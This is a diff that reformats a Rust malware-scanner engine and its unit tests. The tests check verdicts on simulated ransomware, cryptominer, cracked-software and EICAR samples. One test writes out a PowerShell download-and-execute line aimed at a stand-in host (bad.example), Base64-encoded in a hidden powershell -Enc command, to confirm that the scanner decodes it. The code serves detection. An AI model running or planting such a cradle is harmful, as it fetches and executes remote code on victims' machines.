@@ -28,7 +28,9 @@ use crate::error::{EngineError, Result};
 use crate::matrix::EvalInput;
 use crate::report::{FileFormat, ScanReport, ThreatVerdict};
 use crate::script::{detect_script_type, unpack_script};
-use crate::signatures::{extract_indicators, derive_behaviors, behavior_label, Behavior, PatternMatcher};
+use crate::signatures::{
+    behavior_label, derive_behaviors, extract_indicators, Behavior, PatternMatcher,
+};
 use memmap2::MmapOptions;
 use std::collections::BTreeSet;
 use std::fs::File;
@@ -270,10 +272,7 @@ fn scan_bytes_inner(path: Option<PathBuf>, bytes: &[u8], in_archive: bool) -> Sc
     // --- Hot-reloadable community rules (custom-rules.json) ---------------
     // Matches only ever raise the verdict and always explain themselves.
     if let Some(hit) = crate::rules::match_external(&blake3_hash, bytes) {
-        detected_behaviors.insert(
-            0,
-            format!("Community rule {}: {}", hit.id, hit.label),
-        );
+        detected_behaviors.insert(0, format!("Community rule {}: {}", hit.id, hit.label));
         if crate::rules::rank(hit.verdict) > crate::rules::rank(verdict) {
             verdict = hit.verdict;
             exact_cause = hit.label;
@@ -315,9 +314,9 @@ fn name_has_rlo(name: &str) -> bool {
 }
 
 const VISIBLE_EXTS: &[&str] = &[
-    "pdf", "jpg", "jpeg", "png", "gif", "bmp", "ico", "doc", "docx", "xls", "xlsx", "ppt",
-    "pptx", "txt", "rtf", "mp3", "mp4", "wav", "avi", "mkv", "zip", "rar", "html", "htm",
-    "json", "xml", "csv", "ini", "log", "md",
+    "pdf", "jpg", "jpeg", "png", "gif", "bmp", "ico", "doc", "docx", "xls", "xlsx", "ppt", "pptx",
+    "txt", "rtf", "mp3", "mp4", "wav", "avi", "mkv", "zip", "rar", "html", "htm", "json", "xml",
+    "csv", "ini", "log", "md",
 ];
 const EXECUTABLE_EXTS: &[&str] = &[
     "exe", "scr", "com", "bat", "cmd", "pif", "js", "jse", "vbs", "vbe", "wsf", "wsh", "ps1",
@@ -364,7 +363,9 @@ pub fn scan_file(path: &Path) -> Result<ScanReport> {
 }
 
 /// Convenience: worst verdict of a set (used for exit codes / summary rows).
-pub fn worst_verdict<'a>(reports: impl IntoIterator<Item = &'a ScanReport>) -> Option<ThreatVerdict> {
+pub fn worst_verdict<'a>(
+    reports: impl IntoIterator<Item = &'a ScanReport>,
+) -> Option<ThreatVerdict> {
     use ThreatVerdict::*;
     let mut worst: Option<ThreatVerdict> = None;
     for r in reports {
@@ -396,7 +397,12 @@ mod tests {
     fn open_source_binary_is_clean_opensource() {
         let bytes = sim::sim_open_source_binary();
         let report = scan_bytes(None, &bytes);
-        assert_eq!(report.verdict, ThreatVerdict::CleanOpenSource, "{}", report.exact_cause_summary);
+        assert_eq!(
+            report.verdict,
+            ThreatVerdict::CleanOpenSource,
+            "{}",
+            report.exact_cause_summary
+        );
         assert!(report.pe_metadata.as_ref().unwrap().is_64bit);
         assert!(!report.pe_metadata.unwrap().authenticode_signed);
     }
@@ -405,7 +411,12 @@ mod tests {
     fn unlicensed_patcher_is_notice_not_virus() {
         let bytes = sim::sim_unlicensed_patcher();
         let report = scan_bytes(Some(PathBuf::from("activator.bat")), &bytes);
-        assert_eq!(report.verdict, ThreatVerdict::NoticeUnlicensedApp, "{}", report.exact_cause_summary);
+        assert_eq!(
+            report.verdict,
+            ThreatVerdict::NoticeUnlicensedApp,
+            "{}",
+            report.exact_cause_summary
+        );
         assert!(report.exact_cause_summary.contains("NO data theft"));
     }
 
@@ -413,7 +424,12 @@ mod tests {
     fn optimizer_is_notice_not_virus() {
         let bytes = sim::sim_registry_optimizer();
         let report = scan_bytes(Some(PathBuf::from("tweak.ps1")), &bytes);
-        assert_eq!(report.verdict, ThreatVerdict::NoticeSystemOptimizer, "{}", report.exact_cause_summary);
+        assert_eq!(
+            report.verdict,
+            ThreatVerdict::NoticeSystemOptimizer,
+            "{}",
+            report.exact_cause_summary
+        );
         assert!(report.exact_cause_summary.contains("No malicious behavior"));
     }
 
@@ -421,7 +437,12 @@ mod tests {
     fn trojanized_crack_is_malicious_threat() {
         let bytes = sim::sim_trojanized_crack();
         let report = scan_bytes(Some(PathBuf::from("game_crack.bat")), &bytes);
-        assert_eq!(report.verdict, ThreatVerdict::MaliciousThreat, "{}", report.exact_cause_summary);
+        assert_eq!(
+            report.verdict,
+            ThreatVerdict::MaliciousThreat,
+            "{}",
+            report.exact_cause_summary
+        );
         assert!(report.exact_cause_summary.starts_with("CRITICAL THREAT"));
         assert!(report.exact_cause_summary.contains("licensing"));
     }
@@ -431,44 +452,72 @@ mod tests {
         let report = scan_bytes(None, &sim::sim_eicar());
         assert_eq!(report.verdict, ThreatVerdict::MaliciousThreat);
         assert!(report.exact_cause_summary.contains("EICAR"));
-        assert!(report.detected_behaviors.iter().any(|b| b.contains("EICAR")));
+        assert!(report
+            .detected_behaviors
+            .iter()
+            .any(|b| b.contains("EICAR")));
     }
 
     #[test]
     fn ransomware_is_malicious() {
         let report = scan_bytes(Some(PathBuf::from("encrypt.ps1")), &sim::sim_ransomware());
-        assert_eq!(report.verdict, ThreatVerdict::MaliciousThreat, "{}", report.exact_cause_summary);
-        assert!(report.exact_cause_summary.contains("Shadow Copy") || report.exact_cause_summary.contains("encrypt"));
+        assert_eq!(
+            report.verdict,
+            ThreatVerdict::MaliciousThreat,
+            "{}",
+            report.exact_cause_summary
+        );
+        assert!(
+            report.exact_cause_summary.contains("Shadow Copy")
+                || report.exact_cause_summary.contains("encrypt")
+        );
     }
 
     #[test]
     fn cryptominer_is_malicious() {
         let report = scan_bytes(Some(PathBuf::from("mine.bat")), &sim::sim_cryptominer());
-        assert_eq!(report.verdict, ThreatVerdict::MaliciousThreat, "{}", report.exact_cause_summary);
+        assert_eq!(
+            report.verdict,
+            ThreatVerdict::MaliciousThreat,
+            "{}",
+            report.exact_cause_summary
+        );
         assert!(report.exact_cause_summary.contains("mining pool"));
     }
 
     #[test]
     fn benign_text_is_clean() {
         let report = scan_bytes(None, &sim::sim_benign_text());
-        assert_eq!(report.verdict, ThreatVerdict::Clean, "{}", report.exact_cause_summary);
+        assert_eq!(
+            report.verdict,
+            ThreatVerdict::Clean,
+            "{}",
+            report.exact_cause_summary
+        );
     }
 
     #[test]
     fn base64_powershell_payload_is_unpacked() {
         // PowerShell -EncodedCommand of: "Invoke-Expression $env:TEMP\payload.ps1"
         let inner = "IEX (New-Object Net.WebClient).DownloadString('http://bad.example/x')";
-        let utf16: Vec<u8> = inner
-            .encode_utf16()
-            .flat_map(|u| u.to_le_bytes())
-            .collect();
+        let utf16: Vec<u8> = inner.encode_utf16().flat_map(|u| u.to_le_bytes()).collect();
         use base64::Engine;
         let b64 = base64::engine::general_purpose::STANDARD.encode(&utf16);
         let script = format!("powershell.exe -NoP -NonI -W Hidden -Enc {b64}\n").into_bytes();
         let report = scan_bytes(Some(PathBuf::from("drop.ps1")), &script);
-        assert!(report.script_metadata.as_ref().unwrap().decoded_base64_layers >= 1);
+        assert!(
+            report
+                .script_metadata
+                .as_ref()
+                .unwrap()
+                .decoded_base64_layers
+                >= 1
+        );
         // The decoded payload contains a URL + WebClient exfil primitive
-        assert!(!report.network_indicators.is_empty(), "URL should surface after Base64 decode");
+        assert!(
+            !report.network_indicators.is_empty(),
+            "URL should surface after Base64 decode"
+        );
     }
 
     #[test]
@@ -477,11 +526,12 @@ mod tests {
         let report = scan_bytes(Some(PathBuf::from("x.ps1")), script);
         // After collapsing 'Amsi'+'ScanBuffer' the AMSI marker must be visible,
         // and with VirtualProtect present the derived bypass behavior fires.
-        assert!(report
-            .matched_profiles
-            .iter()
-            .any(|p| matches!(p, crate::report::BehavioralProfile::MaliciousThreat(_)))
-            || report.detected_behaviors.iter().any(|d| d.contains("AMSI")),
+        assert!(
+            report
+                .matched_profiles
+                .iter()
+                .any(|p| matches!(p, crate::report::BehavioralProfile::MaliciousThreat(_)))
+                || report.detected_behaviors.iter().any(|d| d.contains("AMSI")),
             "AMSI co-occurrence should fire after deobfuscation: {:?}",
             report.detected_behaviors
         );
